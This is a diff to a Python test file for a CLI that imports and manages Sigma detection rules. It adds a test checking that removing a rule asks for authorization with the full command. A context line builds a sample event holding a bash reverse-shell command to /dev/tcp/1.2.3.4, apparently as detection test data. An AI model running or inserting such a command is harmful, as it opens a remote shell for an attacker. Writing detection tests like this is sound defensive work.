@@ -201,6 +201,15 @@ class Store(unittest.TestCase):
         self.assertEqual(rc, 0)
         self.assertEqual([r.id for r in sigma.load_rules()], ["0b0b7a2c-0000-4000-8000-000000000001"])
 
+    def test_removing_asks_with_the_whole_order(self):
+        """El pase (y lo que queda apuntado) dice qué regla se quita."""
+        from arx import accounts
+        self.assertEqual(self.run_cli("sigma", "import", str(self.src))[0], 0)
+        asked = []
+        with mock.patch.object(accounts, "authorize_creds", lambda perm, action: asked.append((perm, action))):
+            self.assertEqual(self.run_cli("sigma", "rm", "rs-1")[0], 1)
+        self.assertEqual(asked, [("configure", "sigma rm rs-1")])
+
     def test_test_command(self):
         e = Path(self.tmp) / "e.json"
         e.write_text(json.dumps({"Image": "/bin/bash", "CommandLine": "bash -i >& /dev/tcp/1.2.3.4/1 0>&1"}))
